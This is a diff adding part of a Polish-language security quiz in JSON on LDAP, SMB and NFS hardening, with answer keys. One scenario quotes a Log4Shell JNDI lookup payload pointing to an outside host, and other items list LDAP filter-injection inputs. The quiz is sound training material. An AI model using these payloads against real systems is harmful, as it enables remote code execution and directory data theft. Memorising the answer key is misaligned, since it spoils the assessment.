+        "B": "Drzewo zależności",
+        "C": "Przechwycić port 389",
+        "D": "Test logowania z pustym hasłem"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Klient SMB 2/3.",
+      "code": "Skaner SCA wskazuje jcifs 1.3."
+    },
+    {
+      "question": "jcifs w zależnościach — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Parametry {0} lub LdapEncoder",
+        "B": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "C": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "D": "smbj lub jcifs-ng"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Klient SMB 2/3.",
+      "code": "Skaner SCA wskazuje jcifs 1.3."
+    },
+    {
+      "question": "LDAP signing w AD — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Simple bind przez ldap:// bez TLS",
+        "B": "Klienci używają niepodpisanego LDAP",
+        "C": "Unauthenticated bind traktowany jako sukces",
+        "D": "Filtr sklejony z wejścia"
+      },
+      "correct": "B",
+      "explanation": "Utwardzanie AD.",
+      "code": "Microsoft ostrzega o simple bindach bez podpisu (zdarzenie 2889)."
+    },
+    {
+      "question": "LDAP signing w AD — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Test logowania z pustym hasłem",
+        "B": "Przechwycić port 389",
+        "C": "Zdarzenia 2887/2889 na DC",
+        "D": "Przetestować wejścia *, )(, \\"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Utwardzanie AD.",
+      "code": "Microsoft ostrzega o simple bindach bez podpisu (zdarzenie 2889)."
+    },
+    {
+      "question": "LDAP signing w AD — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "LDAPS lub SASL z podpisywaniem, channel binding",
+        "B": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "C": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "D": "Parametry {0} lub LdapEncoder"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Utwardzanie AD.",
+      "code": "Microsoft ostrzega o simple bindach bez podpisu (zdarzenie 2889)."
+    },
+    {
+      "question": "Na jakim porcie działa LDAP (z ewentualnym StartTLS)?",
+      "options": {
+        "A": "445",
+        "B": "636",
+        "C": "389",
+        "D": "88"
+      },
+      "correct": "C",
+      "explanation": "LDAPS na 636."
+    },
+    {
+      "question": "Na jakim porcie działa LDAPS?",
+      "options": {
+        "A": "389",
+        "B": "3268",
+        "C": "993",
+        "D": "636"
+      },
+      "correct": "D",
+      "explanation": "TLS od początku."
+    },
+    {
+      "question": "Co to jest DN w LDAP?",
+      "options": {
+        "A": "Numer portu",
+        "B": "Unikalna nazwa wpisu w drzewie, np. uid=ola,ou=people,dc=atlas,dc=test",
+        "C": "Nazwa domeny DNS",
+        "D": "Hasło"
+      },
+      "correct": "B",
+      "explanation": "Distinguished Name."
+    },
+    {
+      "question": "Jakie kodowanie mają komunikaty LDAP?",
+      "options": {
+        "A": "ASN.1 BER",
+        "B": "Tekst",
+        "C": "XML",
+        "D": "JSON"
+      },
+      "correct": "A",
+      "explanation": "RFC 4511."
+    },
+    {
+      "question": "Co przesyła simple bind?",
+      "options": {
+        "A": "Certyfikat",
+        "B": "Hash hasła",
+        "C": "DN i hasło jawnym tekstem (bez TLS)",
+        "D": "Bilet Kerberos"
+      },
+      "correct": "C",
+      "explanation": "Wymaga TLS."
+    },
+    {
+      "question": "Co znaczy filtr (mail=*)?",
+      "options": {
+        "A": "Błąd składni",
+        "B": "Wpisy, które mają atrybut mail",
+        "C": "Wpisy bez mail",
+        "D": "Wpisy z mail równym *"
+      },
+      "correct": "B",
+      "explanation": "Obecność."
+    },
+    {
+      "question": "Jak bezpiecznie przekazać wejście do filtru JNDI?",
+      "options": {
+        "A": "URL-encoding",
+        "B": "Sklejenie stringów",
+        "C": "Base64",
+        "D": "search(base, \"(uid={0})\", new Object[]{input}, sc)"
+      },
+      "correct": "D",
+      "explanation": "Escapowanie."
+    },
+    {
+      "question": "Co to jest unauthenticated bind?",
+      "options": {
+        "A": "Simple bind z DN i pustym hasłem traktowany jak anonimowy",
+        "B": "Bind z certyfikatem",
+        "C": "Brak połączenia",
+        "D": "Bind Kerberos"
+      },
+      "correct": "A",
+      "explanation": "RFC 4513."
+    },
+    {
+      "question": "Jak zakodowana jest gwiazdka w wartości filtru LDAP?",
+      "options": {
+        "A": "%2A",
+        "B": "&#42;",
+        "C": "\\2a",
+        "D": "**"
+      },
+      "correct": "C",
+      "explanation": "RFC 4515."
+    },
+    {
+      "question": "Na jakim porcie działa SMB bezpośrednio przez TCP?",
+      "options": {
+        "A": "445",
+        "B": "2049",
+        "C": "139",
+        "D": "137"
+      },
+      "correct": "A",
+      "explanation": "NetBIOS na 137–139."
+    },
+    {
+      "question": "Która wersja SMB była wektorem WannaCry?",
+      "options": {
+        "A": "SMB 3.1.1",
+        "B": "SMB 2.0.2",
+        "C": "SMB 3.0",
+        "D": "SMBv1"
+      },
+      "correct": "D",
+      "explanation": "EternalBlue."
+    },
+    {
+      "question": "Co dodaje SMB 3.1.1?",
+      "options": {
+        "A": "Tylko SMBv1",
+        "B": "Pre-auth integrity (SHA-512) i AES-GCM",
+        "C": "Brak szyfrowania",
+        "D": "NetBIOS"
+      },
+      "correct": "B",
+      "explanation": "Integralność negocjacji."
+    },
+    {
+      "question": "Przed czym chroni wymóg podpisywania SMB?",
+      "options": {
+        "A": "Przed NTLM relay i modyfikacją wiadomości",
+        "B": "Przed skanowaniem",
+        "C": "Przed ransomware",
+        "D": "Przed DoS"
+      },
+      "correct": "A",
+      "explanation": "Integralność."
+    },
+    {
+      "question": "Na jakim porcie działa NFS?",
+      "options": {
+        "A": "445",
+        "B": "389",
+        "C": "2049",
+        "D": "111"
+      },
+      "correct": "C",
+      "explanation": "Portmapper na 111."
+    },
+    {
+      "question": "Co robi root_squash?",
+      "options": {
+        "A": "Szyfruje dane",
+        "B": "Usuwa pliki roota",
+        "C": "Blokuje NFSv3",
+        "D": "Mapuje uid 0 klienta na nobody"
+      },
+      "correct": "D",
+      "explanation": "65534."
+    },
+    {
+      "question": "Na czym polega słabość AUTH_SYS?",
+      "options": {
+        "A": "Brak portu",
+        "B": "Klient sam deklaruje uid/gid, a serwer mu wierzy",
+        "C": "Szyfruje za słabo",
+        "D": "Wymaga Kerberosa"
+      },
+      "correct": "B",
+      "explanation": "Zaufanie do klienta."
+    },
+    {
+      "question": "Która opcja NFSv4 daje szyfrowanie?",
+      "options": {
+        "A": "sec=sys",
+        "B": "sec=none",
+        "C": "sec=krb5p",
+        "D": "sec=krb5"
+      },
+      "correct": "C",
+      "explanation": "krb5i — integralność."
+    },
+    {
+      "question": "Jaki dialekt wynegocjował lokalny serwer SMB w laboratorium?",
+      "options": {
+        "A": "2.0.2",
+        "B": "3.0",
+        "C": "1.0",
+        "D": "3.1.1"
+      },
+      "correct": "D",
+      "explanation": "Najwyższy wspólny."
+    },
+    {
+      "question": "Co zwróciło wyszukiwanie z wejściem „*” sklejonym w filtr?",
+      "options": {
+        "A": "Wszystkich użytkowników",
+        "B": "Błąd składni",
+        "C": "Nikogo",
+        "D": "Tylko ola"
+      },
+      "correct": "A",
+      "explanation": "Laboratorium."
+    },
+    {
+      "question": "Która biblioteka Java obsługuje SMB 2/3?",
+      "options": {
+        "A": "jcifs 1.x",
+        "B": "smbj",
+        "C": "JNDI",
+        "D": "Commons Net"
+      },
+      "correct": "B",
+      "explanation": "jcifs-ng też."
+    },
+    {
+      "question": "Ilu użytkowników zwróciło wejście „*”?",
+      "options": {
+        "A": "0",
+        "B": "1",
+        "C": "2",
+        "D": "4 (wszystkich)"
+      },
+      "correct": "D",
+      "explanation": "Laboratorium.",
+      "code": "Kod: ctx.search(base, \"(&(uid=\" + q + \")(objectClass=person))\", sc). Laboratorium dla q = \"ola\" → [ola], q = \"*\" → [ola, jan, ewa, svc-app], q = \"e*\" → [ewa]. Wyjaśnij i popraw."
+    },
+    {
+      "question": "Jak JNDI koduje * w argumencie {0}?",
+      "options": {
+        "A": "\\2a",
+        "B": "%2A",
+        "C": "**",
+        "D": "\\*"
+      },
+      "correct": "A",
+      "explanation": "RFC 4515.",
+      "code": "Kod: ctx.search(base, \"(&(uid=\" + q + \")(objectClass=person))\", sc). Laboratorium dla q = \"ola\" → [ola], q = \"*\" → [ola, jan, ewa, svc-app], q = \"e*\" → [ewa]. Wyjaśnij i popraw."
+    },
+    {
+      "question": "Jak nazywa się bind z DN i pustym hasłem?",
+      "options": {
+        "A": "Strong bind",
+        "B": "Unauthenticated bind",
+        "C": "SASL bind",
+        "D": "Kerberos bind"
+      },
+      "correct": "B",
+      "explanation": "RFC 4513.",
+      "code": "Logowanie w aplikacji: bind DN-em użytkownika i podanym hasłem; sukces = zalogowany. Laboratorium: dobre hasło OK, złe FAIL, puste OK. Co się dzieje i jak naprawić po obu stronach?"
+    },
+    {
+      "question": "Gdzie najpierw dodać ochronę?",
+      "options": {
+        "A": "W DNS",
+        "B": "W zaporze",
+        "C": "W aplikacji — odrzucić puste hasło przed bindem",
+        "D": "W przeglądarce"
+      },
+      "correct": "C",
+      "explanation": "Przed bindem.",
+      "code": "Logowanie w aplikacji: bind DN-em użytkownika i podanym hasłem; sukces = zalogowany. Laboratorium: dobre hasło OK, złe FAIL, puste OK. Co się dzieje i jak naprawić po obu stronach?"
+    },
+    {
+      "question": "Co widać w ldap:// bez TLS?",
+      "options": {
+        "A": "Tylko certyfikat",
+        "B": "Nic",
+        "C": "Tylko porty",
+        "D": "DN, hasła, filtry i atrybuty"
+      },
+      "correct": "D",
+      "explanation": "Jawny BER.",
+      "code": "Porównaj przechwycenia: ldap:// (1851 B) i ldaps:// (13121 B) z tymi samymi operacjami. Co widać w pierwszym i skąd różnica rozmiaru?"
+    },
+    {
+      "question": "Dlaczego LDAPS przesłał więcej bajtów?",
+      "options": {
+        "A": "Handshake TLS przy każdym połączeniu",
+        "B": "Więcej wyników",
+        "C": "Kompresja",
+        "D": "Retransmisje"
+      },
+      "correct": "A",
+      "explanation": "Koszt TLS.",
+      "code": "Porównaj przechwycenia: ldap:// (1851 B) i ldaps:// (13121 B) z tymi samymi operacjami. Co widać w pierwszym i skąd różnica rozmiaru?"
+    },
+    {
+      "question": "Jaki dialekt wynegocjowano przy pełnej ofercie?",
+      "options": {
+        "A": "3.0",
+        "B": "2.0.2",
+        "C": "3.1.1",
+        "D": "1.0"
+      },
+      "correct": "C",
+      "explanation": "Najwyższy wspólny.",
+      "code": "SMB2 NEGOTIATE z laboratorium: dialekt 3.1.1, podpisywanie wymagane: tak, szyfr AES-256-GCM; przy ofercie tylko 2.0.2 → 2.0.2; próba SMBv1: connection reset (SMBv1 wyłączony). Co to mówi o konfiguracji serwera i co sprawdzić na serwerze plików firmy?"
+    },
+    {
+      "question": "Co oznacza signing required?",
+      "options": {
+        "A": "Szyfrowanie AES",
+        "B": "Wiadomości muszą być podpisane — utrudnia NTLM relay",
+        "C": "Brak uwierzytelnienia",
+        "D": "Tylko SMBv1"
+      },
+      "correct": "B",
+      "explanation": "Integralność.",
+      "code": "SMB2 NEGOTIATE z laboratorium: dialekt 3.1.1, podpisywanie wymagane: tak, szyfr AES-256-GCM; przy ofercie tylko 2.0.2 → 2.0.2; próba SMBv1: connection reset (SMBv1 wyłączony). Co to mówi o konfiguracji serwera i co sprawdzić na serwerze plików firmy?"
+    },
+    {
+      "question": "Kto ustala uid w AUTH_SYS?",
+      "options": {
+        "A": "DNS",
+        "B": "Kerberos KDC",
+        "C": "Klient",
+        "D": "Serwer"
+      },
+      "correct": "C",
+      "explanation": "Zaufanie do klienta.",
+      "code": "Poświadczenie NFS AUTH_SYS z laboratorium dla uid 0: 00000001000000206b0a50c40000000a6c6170746f702d6f6c610000000000000000000000000000. Rozpisz pola i oceń, co może zrobić użytkownik z rootem na własnym laptopie w podsieci eksportu z no_root_squash."
+    },
+    {
+      "question": "Co nadal może zrobić użytkownik mimo root_squash?",
+      "options": {
+        "A": "Podać dowolny inny uid niż 0",
+        "B": "Zmienić serwer DNS",
+        "C": "Nic",
+        "D": "Tylko czytać jako nobody"
+      },
+      "correct": "A",
+      "explanation": "Tylko uid 0 jest mapowany.",
+      "code": "Poświadczenie NFS AUTH_SYS z laboratorium dla uid 0: 00000001000000206b0a50c40000000a6c6170746f702d6f6c610000000000000000000000000000. Rozpisz pola i oceń, co może zrobić użytkownik z rootem na własnym laptopie w podsieci eksportu z no_root_squash."
+    },
+    {
+      "question": "Która opcja nie pokazuje aplikacji hasła użytkownika?",
+      "options": {
+        "A": "LDAP bind",
+        "B": "Anonimowy bind",
+        "C": "Simple bind przez LDAPS",
+        "D": "OIDC przez IdP"
+      },
+      "correct": "D",
+      "explanation": "Federacja.",
+      "code": "Zaprojektuj logowanie firmowe do nowej aplikacji Spring Boot w firmie z Active Directory. Porównaj: (a) Spring Security LDAP bind do AD, (b) OIDC przez Entra ID/ADFS/Keycloak federowany z AD."
+    },
+    {
+      "question": "Czego brakuje w czystym LDAP bind?",
+      "options": {
+        "A": "DN",
+        "B": "MFA i SSO",
+        "C": "Filtrów",
+        "D": "Szyfrowania przy LDAPS"
+      },
+      "correct": "B",
+      "explanation": "IdP to zapewnia.",
+      "code": "Zaprojektuj logowanie firmowe do nowej aplikacji Spring Boot w firmie z Active Directory. Porównaj: (a) Spring Security LDAP bind do AD, (b) OIDC przez Entra ID/ADFS/Keycloak federowany z AD."
+    },
+    {
+      "question": "Co musi się zgadzać?",
+      "options": {
+        "A": "Nazwa poda",
+        "B": "uid/gid procesu w kontenerze z uprawnieniami na eksporcie",
+        "C": "Wersja Javy",
+        "D": "Adres IP poda"
+      },
+      "correct": "B",
+      "explanation": "AUTH_SYS przenosi uid.",
+      "code": "Wolumen NFS w Kubernetes: pod z runAsUser 1000 dostaje Permission denied przy zapisie, katalog na serwerze należy do uid 2001. Jak to naprawić bez no_root_squash i chmod 777?"
+    },
+    {
+      "question": "Które rozwiązanie jest złe?",
+      "options": {
+        "A": "runAsUser zgodny",
+        "B": "fsGroup",
+        "C": "chmod 777 na eksporcie",
+        "D": "EFS Access Point"
+      },
+      "correct": "C",
+      "explanation": "Wszyscy piszą.",
+      "code": "Wolumen NFS w Kubernetes: pod z runAsUser 1000 dostaje Permission denied przy zapisie, katalog na serwerze należy do uid 2001. Jak to naprawić bez no_root_squash i chmod 777?"
+    },
+    {
+      "question": "Jaka podatność jest celem?",
+      "options": {
+        "A": "Log4Shell (CVE-2021-44228)",
+        "B": "regreSSHion",
+        "C": "LDAP injection",
+        "D": "EternalBlue"
+      },
+      "correct": "A",
+      "explanation": "JNDI lookup.",
+      "code": "W logach aplikacji pojawia się wpis z nagłówka User-Agent: ${jndi:ldap://203.0.113.50:1389/a}. Co to jest, kiedy byłoby groźne i co sprawdzić?"
+    },
+    {
+      "question": "Jaka kontrola sieciowa ogranicza skutki?",
+      "options": {
+        "A": "Wyłączenie DNS",
+        "B": "SMBv1",
+        "C": "Otwarcie 389 na świat",
+        "D": "Blokada wychodzącego LDAP/RMI z serwerów"
+      },
+      "correct": "D",
+      "explanation": "Egress.",
+      "code": "W logach aplikacji pojawia się wpis z nagłówka User-Agent: ${jndi:ldap://203.0.113.50:1389/a}. Co to jest, kiedy byłoby groźne i co sprawdzić?"
+    },
+    {
+      "question": "Czy włączyć SMBv1 na głównym serwerze plików?",
+      "options": {
+        "A": "Tylko w nocy",
+        "B": "Tylko dla administratorów",
+        "C": "Nie",
+        "D": "Tak"
+      },
+      "correct": "C",
+      "explanation": "EternalBlue.",
+      "code": "Stara drukarka wielofunkcyjna skanuje do udziału SMB i działa tylko z SMBv1. Właściciel biznesowy chce włączyć SMBv1 na serwerze plików. Zaproponuj rozwiązanie."
+    },
+    {
+      "question": "Jaka alternatywa dla skanowania jest bezpieczniejsza?",
+      "options": {
+        "A": "Skan do SFTP lub e-maila",
+        "B": "Telnet",
+        "C": "NetBIOS",
+        "D": "TFTP"
+      },
+      "correct": "A",
+      "explanation": "Inny kanał.",
+      "code": "Stara drukarka wielofunkcyjna skanuje do udziału SMB i działa tylko z SMBv1. Właściciel biznesowy chce włączyć SMBv1 na serwerze plików. Zaproponuj rozwiązanie."
+    },
+    {
+      "question": "Który punkt zapobiega wstrzyknięciu filtru?",
+      "options": {
+        "A": "LDAPS",
+        "B": "Filtry z parametrami",
+        "C": "Monitoring",
+        "D": "Paginacja"
+      },
+      "correct": "B",
+      "explanation": "{0}.",
+      "code": "Napisz listę kontroli dla audytu integracji aplikacji z LDAP (8 punktów)."
+    },
+    {
+      "question": "Który punkt chroni hasła w transporcie?",
+      "options": {
+        "A": "Konto tylko do odczytu",
+        "B": "Mapowanie ról",
+        "C": "sizeLimit",
+        "D": "LDAPS lub wymagany StartTLS"
+      },
+      "correct": "D",
+      "explanation": "Szyfrowanie.",
+      "code": "Napisz listę kontroli dla audytu integracji aplikacji z LDAP (8 punktów)."
+    }
+  ]
 }
